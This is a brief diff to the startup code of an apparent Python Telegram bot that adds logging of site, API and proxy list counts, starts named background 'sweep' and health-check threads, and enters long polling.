-    threading.Thread(target=_health_loop, daemon=True).start()
+    log.info(f"{BOT_NAME} — sites={len(_read_lines(F_SITES))} "
+             f"apis={len(_read_lines(F_APIS))} proxies={len(_read_lines(F_PROXY))}")
+    threading.Thread(target=_bg_loop, daemon=True, name="sweep-loop").start()
+    threading.Thread(target=_health_loop, daemon=True, name="health-loop").start()
     try: asyncio.run(_health_all())
     except Exception: pass
 
+    log.info("[main] entering infinity_polling")
     bot.infinity_polling(allowed_updates=telebot.util.update_types,
                          skip_pending=True, timeout=60, long_polling_timeout=60)
